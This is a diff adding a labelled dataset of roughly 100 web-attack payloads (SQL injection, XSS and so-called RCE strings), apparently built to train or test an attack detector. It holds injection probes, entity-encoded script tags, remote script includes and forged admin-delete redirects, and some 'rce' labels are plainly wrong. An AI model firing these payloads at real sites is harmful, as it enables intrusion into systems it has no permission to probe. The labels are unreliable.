@@ -1,0 +1,101 @@
+{"label": "attack", "category": "sqli", "payload": " -- &password="}
+{"label": "attack", "category": "sqli", "payload": " or (EXISTS)"}
+{"label": "attack", "category": "sqli", "payload": " or 1 --'"}
+{"label": "attack", "category": "sqli", "payload": "!"}
+{"label": "attack", "category": "sqli", "payload": "\"^\""}
+{"label": "attack", "category": "sqli", "payload": "%20'sleep%2050'"}
+{"label": "attack", "category": "sqli", "payload": "%21"}
+{"label": "attack", "category": "sqli", "payload": "%26"}
+{"label": "attack", "category": "sqli", "payload": "%28"}
+{"label": "attack", "category": "sqli", "payload": "%2A%28%7C%28mail%3D%2A%29%29"}
+{"label": "attack", "category": "sqli", "payload": "%7C"}
+{"label": "attack", "category": "sqli", "payload": "%C0%80%27%C0%80%C0%80%C0%80O%C0%82R%C0%80%C0%801%C0%80%C0%A11"}
+{"label": "attack", "category": "sqli", "payload": "&"}
+{"label": "attack", "category": "sqli", "payload": "' '"}
+{"label": "attack", "category": "sqli", "payload": "'*'"}
+{"label": "attack", "category": "sqli", "payload": "'-'"}
+{"label": "attack", "category": "sqli", "payload": "'^'"}
+{"label": "attack", "category": "sqli", "payload": "'sqlattempt1"}
+{"label": "attack", "category": "sqli", "payload": "(sqlattempt2)"}
+{"label": "attack", "category": "sqli", "payload": "(sqlvuln)"}
+{"label": "attack", "category": "sqli", "payload": "(||6)"}
+{"label": "attack", "category": "sqli", "payload": ")"}
+{"label": "attack", "category": "sqli", "payload": "*(|(objectclass=*))"}
+{"label": "attack", "category": "sqli", "payload": "+sqlvuln"}
+{"label": "attack", "category": "sqli", "payload": ",@variable"}
+{"label": "attack", "category": "sqli", "payload": "21 %"}
+{"label": "attack", "category": "sqli", "payload": "28 %"}
+{"label": "attack", "category": "sqli", "payload": "3.10E+17"}
+{"label": "attack", "category": "sqli", "payload": "<>\"'%;)(&+"}
+{"label": "attack", "category": "sqli", "payload": "@var select @var as var into temp end --"}
+{"label": "attack", "category": "sqli", "payload": "PRINT"}
+{"label": "attack", "category": "sqli", "payload": "a'"}
+{"label": "attack", "category": "sqli", "payload": "as"}
+{"label": "attack", "category": "sqli", "payload": "asc"}
+{"label": "attack", "category": "sqli", "payload": "bfilename"}
+{"label": "attack", "category": "sqli", "payload": "char%4039%41%2b%40SELECT"}
+{"label": "attack", "category": "sqli", "payload": "delete"}
+{"label": "attack", "category": "sqli", "payload": "handler"}
+{"label": "attack", "category": "sqli", "payload": "or"}
+{"label": "attack", "category": "sqli", "payload": "procedure"}
+{"label": "attack", "category": "sqli", "payload": "replace"}
+{"label": "attack", "category": "sqli", "payload": "sqlvuln"}
+{"label": "attack", "category": "sqli", "payload": "sqlvuln;"}
+{"label": "attack", "category": "sqli", "payload": "to_timestamp_tz"}
+{"label": "attack", "category": "sqli", "payload": "update"}
+{"label": "attack", "category": "xss", "payload": "&#00060"}
+{"label": "attack", "category": "xss", "payload": "&#39;&#88;&#83;&#83;&#39;&#41;>"}
+{"label": "attack", "category": "xss", "payload": "&#X000003C"}
+{"label": "attack", "category": "xss", "payload": "&#X000003c"}
+{"label": "attack", "category": "xss", "payload": "&#X000003c;"}
+{"label": "attack", "category": "xss", "payload": "&#X00003C"}
+{"label": "attack", "category": "xss", "payload": "&#X00003c"}
+{"label": "attack", "category": "xss", "payload": "&#X00003c;"}
+{"label": "attack", "category": "xss", "payload": "&#X0003C"}
+{"label": "attack", "category": "xss", "payload": "&#X0003C;"}
+{"label": "attack", "category": "xss", "payload": "&#X0003c"}
+{"label": "attack", "category": "xss", "payload": "&#X0003c;"}
+{"label": "attack", "category": "xss", "payload": "&#X003C;"}
+{"label": "attack", "category": "xss", "payload": "&#X03C"}
+{"label": "attack", "category": "xss", "payload": "&#X03c"}
+{"label": "attack", "category": "xss", "payload": "&#X3c;"}
+{"label": "attack", "category": "xss", "payload": "&#x000003C"}
+{"label": "attack", "category": "xss", "payload": "&#x000003C;"}
+{"label": "attack", "category": "xss", "payload": "&#x000003c"}
+{"label": "attack", "category": "xss", "payload": "&#x00003C"}
+{"label": "attack", "category": "xss", "payload": "&#x00003c;"}
+{"label": "attack", "category": "xss", "payload": "&#x0003C"}
+{"label": "attack", "category": "xss", "payload": "&#x0003C;"}
+{"label": "attack", "category": "xss", "payload": "&#x003C;"}
+{"label": "attack", "category": "xss", "payload": "&#x003c;"}
+{"label": "attack", "category": "xss", "payload": "&#x03C"}
+{"label": "attack", "category": "xss", "payload": "&#x03c;"}
+{"label": "attack", "category": "xss", "payload": "&#x3C"}
+{"label": "attack", "category": "xss", "payload": "&#x3c"}
+{"label": "attack", "category": "xss", "payload": "&#x3c;"}
+{"label": "attack", "category": "xss", "payload": "&LT"}
+{"label": "attack", "category": "xss", "payload": "&lt;"}
+{"label": "attack", "category": "xss", "payload": "&lt;!--[if gte IE 4]&gt;               "}
+{"label": "attack", "category": "xss", "payload": "<;!--[if gte IE 4]>;           "}
+{"label": "attack", "category": "xss", "payload": "<;HTML xmlns:xss>;"}
+{"label": "attack", "category": "xss", "payload": "<;IFRAME SRC=http://ha.ckers.org/scriptlet.html <;"}
+{"label": "attack", "category": "xss", "payload": "<;IMG SRC=&;#x6A&;#x61&;#x76&;#x61&;#x73&;#x63&;#x72&;#x69&;#x70&;#x74&;#x3A&;#x61&;#x6C&;#x65&;#x72&;#x74&;#x28&;#x27&;#x58&;#x53&;#x53&;#x27&;#x29>;"}
+{"label": "attack", "category": "xss", "payload": "<;SCRIPT SRC=http://ha.ckers.org/xss.js"}
+{"label": "attack", "category": "xss", "payload": "Redirect 302 /a&#46;jpg http&#58;//victimsite&#46;com/admin&#46;asp&deleteuser"}
+{"label": "attack", "category": "xss", "payload": "Redirect 302 /a.jpg http://victimsite.com/admin.asp&;deleteuser"}
+{"label": "attack", "category": "xss", "payload": "Redirect 302 /a.jpg http://victimsite.com/admin.asp&amp;deleteuser"}
+{"label": "attack", "category": "xss", "payload": "Redirect 302 /a.jpg http://victimsite.com/admin.asp&deleteuser"}
+{"label": "attack", "category": "xss", "payload": "\\x3c"}
+{"label": "attack", "category": "xss", "payload": "žscriptualert(EXSSE)ž/scriptu"}
+{"label": "attack", "category": "rce", "payload": "*(|(objectclass=*))"}
+{"label": "attack", "category": "rce", "payload": "%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d"}
+{"label": "attack", "category": "rce", "payload": "&#X3c;"}
+{"label": "attack", "category": "rce", "payload": "<<"}
+{"label": "attack", "category": "rce", "payload": "%"}
+{"label": "attack", "category": "rce", "payload": "%3C%3F"}
+{"label": "attack", "category": "rce", "payload": "%21"}
+{"label": "attack", "category": "rce", "payload": "&#0000060;"}
+{"label": "attack", "category": "rce", "payload": "%2500"}
+{"label": "attack", "category": "rce", "payload": "&#X0003c;"}
+{"label": "attack", "category": "rce", "payload": "&#x0003C;"}
+{"label": "attack", "category": "rce", "payload": "=--"}
